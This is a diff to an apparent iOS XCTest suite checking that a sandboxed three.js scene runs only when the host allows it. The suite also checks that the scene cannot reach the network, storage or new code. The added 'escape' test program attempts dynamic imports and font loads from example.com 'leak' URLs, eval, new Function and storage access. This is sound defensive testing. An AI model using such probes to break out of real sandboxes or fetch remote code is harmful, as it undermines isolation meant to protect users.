@@ -1,3 +1,4 @@
+import CryptoKit
 import XCTest
 import SwiftUI
 import WebKit
@@ -13,6 +14,8 @@ final class AegisUiExampleHostTests: XCTestCase {
         var statuses: [String] = []
         var reports: [String] = []
         var moduleFailures: [String] = []
+        /// The runtime files the page or the Host read, by asset key.
+        var runtimeReads: [String] = []
     }
 
     private func root(_ runtime: String = "2.0.0") throws -> URL {
@@ -21,10 +24,20 @@ final class AegisUiExampleHostTests: XCTestCase {
 
     private func controller(_ name: String, seen: Seen, runtime: String = "2.0.0", autoHeight: Bool = true,
                             maxContentHeight: CGFloat = AegisConfiguration.defaultMaxContentHeight,
-                            appearance: AegisAppearance? = nil) throws -> AegisController {
+                            appearance: AegisAppearance? = nil, sceneScripts: Bool = false,
+                            source: String? = nil) throws -> AegisController {
         let root = try root(runtime)
         let example = root.appendingPathComponent("example", isDirectory: true)
-        let artifactBytes = try Data(contentsOf: example.appendingPathComponent("\(name)-artifact.json"))
+        var artifactBytes = try Data(contentsOf: example.appendingPathComponent("\(name)-artifact.json"))
+        // Another program in the example's place.
+        if let program = source.map({ Data($0.utf8) }) {
+            var delivery = try XCTUnwrap(JSONSerialization.jsonObject(with: artifactBytes) as? [String: Any])
+            var entry = try XCTUnwrap(delivery["source"] as? [String: Any])
+            entry["size_bytes"] = program.count
+            entry["sha256"] = SHA256.hash(data: program).map { String(format: "%02x", $0) }.joined()
+            delivery["source"] = entry
+            artifactBytes = try JSONSerialization.data(withJSONObject: delivery)
+        }
         let artifact = try AegisArtifactDecoder.decode(artifactBytes)
         XCTAssertEqual(artifact.runtime.id, AegisUiRuntimeDecoder.runtimeId)
         let state = try XCTUnwrap(JSONSerialization.jsonObject(
@@ -38,9 +51,10 @@ final class AegisUiExampleHostTests: XCTestCase {
             policy: AegisHostPolicy(enabled: true, runtimes: [artifact.runtime],
                                     surfaceActions: Set(artifact.requiredActions), registeredActions: Set(artifact.requiredActions),
                                     clientEffects: [], fallbackText: "Unavailable"),
-            readSource: { key, _ in try Data(contentsOf: example.appendingPathComponent(key)) },
+            readSource: { key, _ in try source.map { Data($0.utf8) } ?? Data(contentsOf: example.appendingPathComponent(key)) },
             readRuntime: { key in
                 guard allowed.contains(key) else { throw CocoaError(.fileNoSuchFile) }
+                seen.runtimeReads.append(key)
                 return try Data(contentsOf: root.appendingPathComponent(key))
             },
             initialState: AegisSnapshot(revision: revision, inputs: inputs),
@@ -57,7 +71,8 @@ final class AegisUiExampleHostTests: XCTestCase {
             onStatus: { seen.statuses.append($0) },
             autoHeight: autoHeight,
             maxContentHeight: maxContentHeight,
-            appearance: appearance)
+            appearance: appearance,
+            sceneScripts: sceneScripts)
         return AegisController(configuration: configuration)
     }
 
@@ -488,6 +503,80 @@ final class AegisUiExampleHostTests: XCTestCase {
         }
     }
 
+    /// A board whose scene is drawn with three.js, in a real WKWebView: with `sceneScripts` the scene
+    /// draws in its own Worker and follows the program; without it the Host's page never reads
+    /// three.js, the scene is a note and the rest of the board works.
+    func testAThreeJsBoardDrawsOnlyWhenTheHostAllowsIt() async throws {
+        guard #available(iOS 18.0, *) else { throw XCTSkip("AegisController needs iOS 18") }
+        let scene = try XCTUnwrap(UIApplication.shared.connectedScenes.first as? UIWindowScene)
+        let previousKey = scene.windows.first(where: \.isKeyWindow)
+        for allowed in [true, false] {
+            // Verified modules are kept for the process; without them the reads below are this program's.
+            VerifiedAegisAssetsCache.shared.removeAll()
+            let seen = Seen()
+            let controller = try controller("pump-station", seen: seen, runtime: "2.3.0", sceneScripts: allowed)
+            let window = UIWindow(windowScene: scene)
+            window.rootViewController = UIHostingController(rootView: ScrollView { AegisSurface(controller: controller) })
+            window.makeKeyAndVisible()
+            defer {
+                controller.dispose()
+                window.isHidden = true
+                previousKey?.makeKey()
+            }
+            func wait(_ seconds: TimeInterval, until done: () async throws -> Bool) async throws -> Bool {
+                let deadline = Date().addingTimeInterval(seconds)
+                while Date() < deadline {
+                    window.rootViewController?.view.layoutIfNeeded()
+                    if try await done() { return true }
+                    try await Task.sleep(nanoseconds: 100_000_000)
+                }
+                return false
+            }
+            let started = try await wait(25) { controller.phase == .ready && controller.contentHeight != nil }
+            XCTAssertTrue(started, "status \(controller.status), statuses \(seen.statuses)")
+            let webView = try XCTUnwrap(controller.webView)
+            func facts() async throws -> [String: Any] {
+                try await evaluate(webView, """
+                    const stages = globalThis.__lpStages, canvas = document.querySelector('lp-three-scene > .lp-stage-canvas');
+                    const report = canvas ? (await stages.report())[0] : null;
+                    return { settled: stages?.settled === true, canvas: !!canvas, note: !!document.querySelector('lp-three-scene > .lp-scene-note'),
+                             log: (stages?.log ?? []).map(entry => entry.code + ' ' + (entry.message ?? '')),
+                             meshes: report?.meshes ?? 0, text: document.body.innerText };
+                    """) as? [String: Any] ?? [:]
+            }
+            var last: [String: Any] = [:]
+            // A Simulator draws WebGL in software: the first frame may take a while.
+            let drew = try await wait(40) {
+                last = try await facts()
+                return last["settled"] as? Bool == true && (!allowed || (last["meshes"] as? Int ?? 0) > 0)
+            }
+            XCTAssertTrue(drew, "allowed \(allowed): \(last)")
+            XCTAssertEqual(last["canvas"] as? Bool, allowed, "\(last)")
+            XCTAssertEqual(last["note"] as? Bool, !allowed, "\(last)")
+            XCTAssertEqual(last["log"] as? [String], allowed ? [] : ["not_allowed "])
+            XCTAssertEqual(seen.runtimeReads.contains("three-stage.js"), allowed)
+            XCTAssertEqual(seen.moduleFailures, [])
+
+            let tripped = try await evaluate(webView, """
+                const button = [...document.querySelectorAll('button')].find(b => b.textContent.includes('Trip P-101'));
+                button?.click(); return !!button;
+                """) as? Bool
+            XCTAssertEqual(tripped, true)
+            let tookOver = try await wait(20) {
+                last = try await facts()
+                return (last["text"] as? String ?? "").contains("P-103 took over")
+            }
+            XCTAssertTrue(tookOver, "allowed \(allowed): \(last)")
+            XCTAssertEqual(last["log"] as? [String], allowed ? [] : ["not_allowed "])
+            XCTAssertEqual(controller.phase, .ready)
+            // Review evidence only: `TEST_RUNNER_AEGIS_UI_SHOTS=<directory>` saves what was drawn.
+            if let directory = ProcessInfo.processInfo.environment["AEGIS_UI_SHOTS"] {
+                let image = try await drawnCorner(webView).image
+                try image.pngData()?.write(to: URL(fileURLWithPath: directory).appendingPathComponent("pump-station-\(allowed ? "on" : "off").png"))
+            }
+        }
+    }
+
     /// Low `maxContentHeight` (< 220 pt) caps the real WKWebView directly, and `autoHeight: false`
     /// ignores `content_size` notices and obeys a low Host frame height (e.g. 100 pt) without
     /// enforcing the 220 pt minimum.
@@ -559,4 +648,57 @@ final class AegisUiExampleHostTests: XCTestCase {
             }
         }
     }
+
+    /// The page has an origin of its own here, not the opaque one of the Web's sandboxed frame.
+    func testASceneReachesNoNetworkStorageOrNewCode() async throws {
+        guard #available(iOS 18.0, *) else { throw XCTSkip("AegisController needs iOS 18") }
+        let scene = try XCTUnwrap(UIApplication.shared.connectedScenes.first as? UIWindowScene)
+        let previousKey = scene.windows.first(where: \.isKeyWindow)
+        let seen = Seen()
+        let controller = try controller("pump-station", seen: seen, runtime: "2.3.0", sceneScripts: true, source: Self.escape)
+        let window = UIWindow(windowScene: scene)
+        window.rootViewController = UIHostingController(rootView: ScrollView { AegisSurface(controller: controller) })
+        window.makeKeyAndVisible()
+        defer {
+            controller.dispose()
+            window.isHidden = true
+            previousKey?.makeKey()
+        }
+        var text = ""
+        let deadline = Date().addingTimeInterval(40)
+        while Date() < deadline, !text.contains("ran ") {
+            window.rootViewController?.view.layoutIfNeeded()
+            try await Task.sleep(nanoseconds: 100_000_000)
+            if controller.phase == .ready, let webView = controller.webView {
+                text = try await evaluate(webView, "return document.body.innerText") as? String ?? ""
+            }
+        }
+        XCTAssertEqual(text.trimmingCharacters(in: .whitespacesAndNewlines),
+                       "ran control; names ; device constructor,hardwareConcurrency,language,languages,platform,userAgent",
+                       "statuses \(seen.statuses)")
+    }
+
+    /// Everything a scene could try to reach the network, storage or new code with. The first must work.
+    private static let escape = """
+        async function scene({ send }) {
+          const ran = [], attempt = async (name, run) => { try { await run(); ran.push(name); } catch (_) { /* refused */ } };
+          await attempt('control', () => 1);
+          await attempt('import', () => import('https://example.com/leak.js'));
+          await attempt('font', () => new FontFace('x', 'url(https://example.com/leak.woff)').load());
+          await attempt('eval', () => (0, eval)('1'));
+          await attempt('function', () => new Function('return 1')());
+          await attempt('files', () => navigator.storage.getDirectory());
+          await attempt('locks', () => navigator.locks.request('x', () => 1));
+          await attempt('database', () => indexedDB.open('x'));
+          const names = ['fetch', 'XMLHttpRequest', 'WebSocket', 'WebTransport', 'EventSource', 'importScripts', 'Worker', 'BroadcastChannel', 'indexedDB', 'caches', 'cookieStore', 'postMessage'].filter(name => typeof self[name] !== 'undefined');
+          const device = [];
+          for (let at = Object.getPrototypeOf(navigator); at !== Object.prototype; at = Object.getPrototypeOf(at)) device.push(...Object.getOwnPropertyNames(at));
+          send('tried', 'ran ' + ran.join() + '; names ' + names.join() + '; device ' + device.sort().join());
+        }
+        function App() {
+          const [tried, setTried] = useState('waiting');
+          return React.createElement('div', null, React.createElement(ThreeScene, { draw: scene, onEvent: (name, data) => setTried(data) }), React.createElement('p', null, tried));
+        }
+        globalThis.__lpMount(App);
+        """
 }
